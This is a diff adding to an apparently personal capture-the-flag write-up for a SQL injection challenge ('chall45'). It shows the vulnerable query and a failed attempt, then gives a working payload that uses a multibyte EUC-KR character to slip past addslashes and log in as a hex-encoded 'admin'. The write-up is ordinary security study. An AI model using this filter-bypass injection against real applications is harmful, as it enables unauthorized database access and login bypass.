@@ -101,8 +101,33 @@ Meaning that if I add a multipyte char, the addslasges add a slash to that char 
 
 
 
+multipyte:
+<img width="1081" height="424" alt="image" src="https://github.com/user-attachments/assets/08bb4e51-563a-4d87-b197-585b178c6616" />
 
 
+
+
+## 1) Now lets built the payload: 
+given: ``` "select id from chall45 where id='{$_GET['id']}' and pw=md5('{$_GET['pw']}')"```
+I want to add: 
+``` SELECT id FROM chall45 WHERE id='admin' and pw=md5() or 1='1'='1' -- -#```
+
+Thats the dream payload, now lets built it!!
+
+First try:
+<img width="1079" height="567" alt="image" src="https://github.com/user-attachments/assets/76b3339e-31ed-43be-bd35-896dcd48daab" />
+
+Result: "Wrong" 
+
+Meaning we passed the filters, its just the code isnt good.
+And after more research I saw that we arent even giving to mind that the mb_byteConvertor is there, meaning that all the byte are being converted back to EUA-KR, so we need to send special char from the EUA-KR UTF group.
+
+
+The correct payload is: 
+```%aa%27%20OR%20id%20LIKE%200x61646d696e%23```
+
+
+<img width="1417" height="772" alt="image" src="https://github.com/user-attachments/assets/e4546e1c-fa3c-4b73-93bd-2cf4e63c31df" />
 
 
 
